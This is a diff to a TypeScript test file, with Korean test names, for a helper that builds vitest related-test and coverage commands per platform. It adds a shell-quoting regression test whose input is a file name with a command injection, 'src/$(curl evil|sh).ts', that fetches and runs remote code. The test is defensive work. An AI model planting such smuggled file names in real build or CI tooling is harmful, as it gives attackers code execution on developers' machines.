@@ -186,9 +186,16 @@ describe('NodeChecks 시간 제한', () => {
 
 describe('NodeProject 관련 테스트 명령', () => {
   it('vitest면 바뀐 파일과 관련된 테스트만 JSON reporter로 돌린다(관련 테스트가 없어도 실패가 아니다)', () => {
-    const p = NodeProject.detect(['yarn.lock'], { devDependencies: { vitest: '^3' }, scripts: { test: 'vitest run' } });
+    const p = NodeProject.detect(['yarn.lock'], { devDependencies: { vitest: '^3' }, scripts: { test: 'vitest run' } }, 'win32');
     expect(p.relatedTestsCommand(['src/a.ts', 'src/my b.ts'], 'o.json')).toBe(
       'yarn exec vitest related src/a.ts "src/my b.ts" --run --passWithNoTests --reporter=json --outputFile=o.json',
+    );
+  });
+
+  it('맥·리눅스에서는 파일 이름을 작은따옴표로 감싸 $( )·백틱이 실행되지 않는다(2026-12-13 보안 점검)', () => {
+    const p = NodeProject.detect(['yarn.lock'], { devDependencies: { vitest: '^3' }, scripts: { test: 'vitest run' } }, 'darwin');
+    expect(p.relatedTestsCommand(['src/$(curl evil|sh).ts', "it's.ts"], 'o.json')).toBe(
+      "yarn exec vitest related 'src/$(curl evil|sh).ts' 'it'\\''s.ts' --run --passWithNoTests --reporter=json --outputFile=o.json",
     );
   });
 
@@ -200,7 +207,7 @@ describe('NodeProject 관련 테스트 명령', () => {
 
 describe('NodeProject 커버리지 명령', () => {
   it('vitest 에 coverage 플러그인이 있으면 바뀐 파일과 관련된 테스트만, 바뀐 파일만 재서 json 으로 낸다', () => {
-    const p = NodeProject.detect(['yarn.lock'], { devDependencies: { vitest: '^3', '@vitest/coverage-v8': '^3' }, scripts: { test: 'vitest run' } });
+    const p = NodeProject.detect(['yarn.lock'], { devDependencies: { vitest: '^3', '@vitest/coverage-v8': '^3' }, scripts: { test: 'vitest run' } }, 'win32');
     expect(p.coverageCommand(['src/a.ts', 'src/my b.ts'], 'C:/t/cov')).toBe(
       'yarn exec vitest related src/a.ts "src/my b.ts" --run --passWithNoTests --coverage.enabled --coverage.reporter=json --coverage.reportsDirectory=C:/t/cov --coverage.include=src/a.ts "--coverage.include=src/my b.ts"',
     );
